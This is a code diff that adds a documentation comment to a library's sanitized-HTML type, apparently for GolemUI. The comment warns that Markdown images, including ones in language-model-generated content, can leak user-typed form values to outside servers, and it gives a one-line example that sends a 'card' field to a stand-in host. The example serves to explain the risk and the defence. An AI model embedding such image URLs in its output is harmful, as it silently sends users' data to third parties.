@@ -171,6 +171,12 @@ export type SanitizedHtml = string & { readonly [sanitizedHtmlBrand]: true };
  * keep both, so sanitize their output. Micromark and markdown-it escape both with their default
  * options. With server rendering, `parse` also runs in Node.
  *
+ * An image sends a request to its server with no click. In a form or an app that comes from someone
+ * else, such as a language model, the address of a Markdown image can have a value that the user
+ * typed: `![](https://a.example.com/{{ $form.card }})`. No option of GolemUI checks this address.
+ * So `parse` removes the images of other servers, or the page has the header
+ * `Content-Security-Policy` with `img-src` and the servers that you allow.
+ *
  * @example
  * import snarkdown from 'snarkdown';
  *
